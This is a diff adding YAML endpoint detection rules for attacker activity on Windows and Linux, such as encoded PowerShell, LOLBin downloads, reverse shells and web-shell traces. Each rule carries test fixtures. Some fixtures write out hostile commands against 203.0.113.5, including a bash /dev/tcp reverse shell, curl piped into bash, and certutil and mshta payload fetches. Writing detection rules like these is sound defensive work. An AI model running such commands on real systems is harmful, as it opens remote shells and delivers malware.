@@ -1,0 +1,294 @@
+# Programs that attackers use on Windows and Linux computers
+defaults:
+  sources: [windows, linux]
+  event: {category: process, action: process_start, outcome: success, host: ws-021, user: alice}
+rules:
+  - id: VGT-ENDP-001
+    name: Suspicious PowerShell command line
+    severity: high
+    confidence: 70
+    mitre: [T1059.001, T1027]
+    sources: [windows]
+    description: PowerShell started with an encoded command, a hidden window or a download.
+    false_positives: Software distribution and monitoring agents use the same options.
+    investigation: Decode the Base64 text, and look at the parent process.
+    response: Decode the command and check the parent process.
+    logic:
+      query: >-
+        action:process_start process:powershell.exe,pwsh.exe
+        command_line:*-enc*,*downloadstring*,*frombase64string*,"*-w hidden*","*-windowstyle hidden*"
+      group_by: [host, user]
+    tests:
+      fires:
+        - [{process: powershell.exe, command_line: powershell -NoP -enc SQBFAFgA}]
+      quiet:
+        - [{process: powershell.exe, command_line: powershell Get-Service}]
+  - id: VGT-ENDP-002
+    name: Office program started a command interpreter
+    severity: high
+    confidence: 85
+    mitre: [T1566.001, T1204.002, T1059]
+    sources: [windows]
+    description: Word, Excel, PowerPoint or Outlook started a shell or script engine.
+    false_positives: A few add-ins. Exclude them by their command line.
+    investigation: Find the document, and who else received it.
+    response: Isolate the computer, and delete the message from all mailboxes.
+    logic:
+      query: >-
+        action:process_start parent_process:winword.exe,excel.exe,powerpnt.exe,outlook.exe,onenote.exe
+        process:cmd.exe,powershell.exe,pwsh.exe,wscript.exe,cscript.exe,mshta.exe,rundll32.exe,regsvr32.exe
+      group_by: [host, user]
+    tests:
+      fires:
+        - [{parent_process: winword.exe, process: cmd.exe}]
+      quiet:
+        - [{parent_process: explorer.exe, process: cmd.exe}]
+        - [{parent_process: winword.exe, process: splwow64.exe}]
+  - id: VGT-ENDP-003
+    name: Download with certutil
+    severity: high
+    confidence: 85
+    mitre: [T1105, T1140]
+    sources: [windows]
+    description: The certificate tool of Windows was used to download or decode a file.
+    false_positives: Rare. A few scripts of administrators.
+    investigation: Get the file and its hash, and look it up.
+    response: Isolate the computer and block the address in the command.
+    logic: {query: "action:process_start process:certutil.exe command_line:*urlcache*,*verifyctl*,*-decode*,*/decode*", group_by: [host, user]}
+    tests:
+      fires:
+        - [{process: certutil.exe, command_line: "certutil -urlcache -split -f http://203.0.113.5/a.exe"}]
+      quiet:
+        - [{process: certutil.exe, command_line: certutil -store my}]
+  - id: VGT-ENDP-004
+    name: Script or DLL started from the internet by a Windows tool
+    severity: high
+    confidence: 85
+    mitre: [T1218.005, T1218.010, T1218.011]
+    sources: [windows]
+    description: mshta, regsvr32, rundll32 or msiexec was started with a web address.
+    false_positives: Installers that are started with msiexec and an internal address.
+    investigation: Open the address in a sandbox, not on your own computer.
+    response: Isolate the computer and block the address.
+    logic: {query: "action:process_start process:mshta.exe,regsvr32.exe,rundll32.exe,msiexec.exe command_line:*http://*,*https://*,*javascript:*", group_by: [host, user]}
+    tests:
+      fires:
+        - [{process: mshta.exe, command_line: "mshta https://203.0.113.5/x.hta"}]
+      quiet:
+        - [{process: rundll32.exe, command_line: "rundll32 shell32.dll,Control_RunDLL"}]
+  - id: VGT-ENDP-005
+    name: Download with bitsadmin or curl into a public folder
+    severity: medium
+    confidence: 65
+    mitre: [T1197, T1105]
+    sources: [windows]
+    description: A command line tool saved a file to a folder that everybody can write to.
+    false_positives: Scripts of administrators.
+    investigation: See whether the file was started afterwards.
+    response: Get the file, look up its hash, and delete it.
+    logic:
+      query: >-
+        action:process_start process:bitsadmin.exe,curl.exe,wget.exe
+        command_line:*\temp\*,*\users\public\*,*\programdata\*,*%temp%*
+        "http"
+      group_by: [host, user]
+    tests:
+      fires:
+        - [{process: curl.exe, command_line: 'curl http://203.0.113.5/a.exe -o C:\Users\Public\a.exe', raw: curl http 203.0.113.5}]
+      quiet:
+        - [{process: curl.exe, command_line: 'curl http://intranet/health', raw: curl http intranet}]
+  - id: VGT-ENDP-006
+    name: Program started from a temporary or public folder
+    severity: medium
+    confidence: 50
+    mitre: [T1204.002, T1036.005]
+    sources: [windows]
+    description: A program ran from a folder where programs do not belong.
+    false_positives: Installers and updates unpack themselves there.
+    investigation: Look up the hash, and check the signature.
+    response: Get the file for analysis if nobody knows it.
+    suppress_minutes: 720
+    logic: {query: 'action:process_start source_type:windows process_path:*\users\public\*,*\windows\temp\*,*\perflogs\*,*\$recycle.bin\*', group_by: [host, process]}
+    tests:
+      fires:
+        - [{source_type: windows, process: a.exe, process_path: 'C:\Users\Public\a.exe'}]
+      quiet:
+        - [{source_type: windows, process: word.exe, process_path: 'C:\Program Files\Office\word.exe'}]
+  - id: VGT-ENDP-007
+    name: System program in the wrong folder
+    severity: high
+    confidence: 85
+    mitre: [T1036.005]
+    sources: [windows]
+    description: A program with the name of a Windows component ran from another folder.
+    false_positives: Very rare.
+    investigation: Compare the hash with the real file.
+    response: Isolate the computer. This is how malware hides in the process list.
+    logic: {query: 'action:process_start source_type:windows process:svchost.exe,lsass.exe,services.exe,winlogon.exe,csrss.exe,smss.exe process_path:* -process_path:*\windows\system32\*,*\windows\syswow64\*', group_by: [host, process]}
+    tests:
+      fires:
+        - [{source_type: windows, process: svchost.exe, process_path: 'C:\ProgramData\svchost.exe'}]
+      quiet:
+        - [{source_type: windows, process: svchost.exe, process_path: 'C:\Windows\System32\svchost.exe'}]
+  - id: VGT-ENDP-008
+    name: Remote code run through WMI
+    severity: high
+    confidence: 75
+    mitre: [T1047]
+    sources: [windows]
+    description: wmic was used to start a process, or WMI started a command interpreter.
+    false_positives: Inventory and software distribution systems.
+    investigation: Look for a logon from another computer in the minute before.
+    response: Check the computer that started it.
+    logic: {query: 'action:process_start command_line:"*process call create*"', group_by: [host, user]}
+    tests:
+      fires:
+        - [{process: wmic.exe, command_line: 'wmic /node:srv1 process call create "cmd /c calc"'}]
+      quiet:
+        - [{process: wmic.exe, command_line: wmic cpu get name}]
+  - id: VGT-ENDP-009
+    name: Shell started by the WMI provider
+    severity: high
+    confidence: 75
+    mitre: [T1047]
+    sources: [windows]
+    description: WmiPrvSE started a command interpreter. Impacket and similar tools leave this trace.
+    false_positives: Management systems that run scripts through WMI.
+    investigation: The command line of Impacket ends with a redirect to ADMIN$.
+    response: Isolate the computer and check the account that signed in before.
+    logic: {query: "action:process_start parent_process:wmiprvse.exe process:cmd.exe,powershell.exe,pwsh.exe,cscript.exe,wscript.exe", group_by: [host, user]}
+    tests:
+      fires:
+        - [{parent_process: wmiprvse.exe, process: cmd.exe}]
+      quiet:
+        - [{parent_process: wmiprvse.exe, process: wmiapsrv.exe}]
+  - id: VGT-ENDP-010
+    name: Reverse shell on Linux
+    severity: critical
+    confidence: 90
+    mitre: [T1059.004]
+    sources: [linux]
+    description: A command line that connects a shell to a network address.
+    false_positives: Penetration tests.
+    investigation: The address in the command is the server of the attacker.
+    response: Isolate the server, keep its memory, and block the address.
+    logic: {query: 'action:process_start,privilege_use command_line:*/dev/tcp/*,"*nc -e*","*ncat -e*","*bash -i*>&*","*socket.socket*subprocess*"', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, process: bash, command_line: "bash -i >& /dev/tcp/203.0.113.5/443 0>&1"}]
+      quiet:
+        - [{source_type: linux, process: bash, command_line: bash /opt/backup.sh}]
+  - id: VGT-ENDP-011
+    name: Script piped from the internet into a shell
+    severity: medium
+    confidence: 60
+    mitre: [T1105, T1059.004]
+    sources: [linux]
+    description: curl or wget output went straight into a shell.
+    false_positives: Many vendors describe their installation this way.
+    investigation: Read the script at the address.
+    response: Ask the person who ran it. Isolate the server if nobody did.
+    logic: {query: 'action:process_start,privilege_use command_line:*curl*|*sh*,*wget*|*sh*,*curl*|*python*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, command_line: "sh -c curl -s http://203.0.113.5/i.sh | bash"}]
+      quiet:
+        - [{source_type: linux, command_line: "curl -s https://intranet/health"}]
+  - id: VGT-ENDP-012
+    name: Web server process started a shell
+    severity: critical
+    confidence: 85
+    mitre: [T1505.003, T1190]
+    description: A web server or application server started a command interpreter.
+    false_positives: Older applications that call programs. Exclude them by their command line.
+    investigation: Look for new files in the web folder, and for POST requests at that moment.
+    response: Isolate the server. This is the usual trace of a web shell.
+    logic: {query: "action:process_start parent_process:w3wp.exe,httpd.exe,nginx.exe,tomcat*.exe,php-cgi.exe,httpd,nginx,apache2,php-fpm* process:cmd.exe,powershell.exe,sh,bash,dash,whoami*,python*", group_by: [host]}
+    tests:
+      fires:
+        - [{parent_process: w3wp.exe, process: cmd.exe}]
+      quiet:
+        - [{parent_process: w3wp.exe, process: csc.exe}]
+  - id: VGT-ENDP-013
+    name: Code injected into another process
+    severity: high
+    confidence: 65
+    mitre: [T1055]
+    sources: [windows]
+    description: A process started a thread in another process (Sysmon event 8).
+    false_positives: Security products, debuggers and accessibility tools.
+    investigation: Check the signature of the source program.
+    response: Isolate the computer if the source program is unknown.
+    logic: {query: 'action:process_injected -process:csrss.exe,wmiprvse.exe,msmpeng.exe', group_by: [host, process]}
+    tests:
+      fires:
+        - [{action: process_injected, process: a.exe, file_path: 'C:\Windows\explorer.exe'}]
+      quiet:
+        - [{action: process_injected, process: msmpeng.exe, file_path: 'C:\Windows\explorer.exe'}]
+  - id: VGT-ENDP-014
+    name: DLL loaded from a folder that users can write to
+    severity: high
+    confidence: 65
+    mitre: [T1574.001]
+    sources: [windows]
+    description: An unsigned DLL was loaded from a user folder, a sign of DLL hijacking or side-loading.
+    false_positives: Programs that install into the user profile, such as chat and meeting clients.
+    investigation: Check whether a signed program was copied next to the DLL.
+    response: Get both files, look up the hashes, and isolate the computer if they are unknown.
+    suppress_minutes: 720
+    logic: {query: 'action:image_loaded fields.signed:false file_path:*\appdata\*,*\temp\*,*\users\public\*,*\programdata\*', group_by: [host, process]}
+    tests:
+      fires:
+        - [{action: image_loaded, process: onedrive.exe, file_path: 'C:\Users\alice\AppData\Local\Temp\version.dll', fields: {signed: "false"}}]
+      quiet:
+        - [{action: image_loaded, process: onedrive.exe, file_path: 'C:\Users\alice\AppData\Local\x.dll', fields: {signed: "true"}}]
+        - [{action: image_loaded, process: a.exe, file_path: 'C:\Program Files\a\x.dll', fields: {signed: "false"}}]
+  - id: VGT-ENDP-015
+    name: System DLL loaded from outside the Windows folder
+    severity: high
+    confidence: 80
+    mitre: [T1574.001]
+    sources: [windows]
+    description: A DLL with the name of a Windows component came from another folder.
+    false_positives: A few programs bring their own copy.
+    investigation: Compare the hash with the file in System32.
+    response: Isolate the computer and get the file.
+    logic: {query: 'action:image_loaded file_path:*\version.dll,*\dbghelp.dll,*\wtsapi32.dll,*\userenv.dll,*\cryptsp.dll,*\dwmapi.dll,*\uxtheme.dll,*\winhttp.dll -file_path:*\windows\*,*\program?files*,"*\\program files*"', group_by: [host, process]}
+    tests:
+      fires:
+        - [{action: image_loaded, process: update.exe, file_path: 'D:\share\version.dll'}]
+      quiet:
+        - [{action: image_loaded, process: update.exe, file_path: 'C:\Windows\System32\version.dll'}]
+  - id: VGT-ENDP-016
+    name: Remote administration tool started
+    severity: medium
+    confidence: 55
+    mitre: [T1219]
+    sources: [windows]
+    description: AnyDesk, TeamViewer, ScreenConnect or a similar tool was started.
+    false_positives: The tool that your own support uses. Exclude it.
+    investigation: Ask the user who is connected.
+    response: End the connection and remove the tool if your support does not use it.
+    suppress_minutes: 1440
+    logic: {query: "action:process_start process:anydesk.exe,teamviewer.exe,screenconnect*.exe,rustdesk.exe,atera*.exe,splashtop*.exe,ngrok.exe", group_by: [host, process]}
+    tests:
+      fires:
+        - [{process: anydesk.exe}]
+      quiet:
+        - [{process: mstsc.exe}]
+  - id: VGT-ENDP-017
+    name: Container started with full rights on the host
+    severity: high
+    confidence: 70
+    mitre: [T1611, T1610]
+    sources: [linux]
+    description: A container was started as privileged, or with the disk of the host.
+    false_positives: Monitoring agents and storage drivers.
+    investigation: Check the image and who started it.
+    response: Stop the container if nobody knows it.
+    logic: {query: 'action:process_start,privilege_use command_line:"*docker run*--privileged*","*docker run*-v /:/*","*docker run*--pid=host*"', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, command_line: "docker run --privileged -it alpine sh"}]
+      quiet:
+        - [{source_type: linux, command_line: docker run -d nginx}]
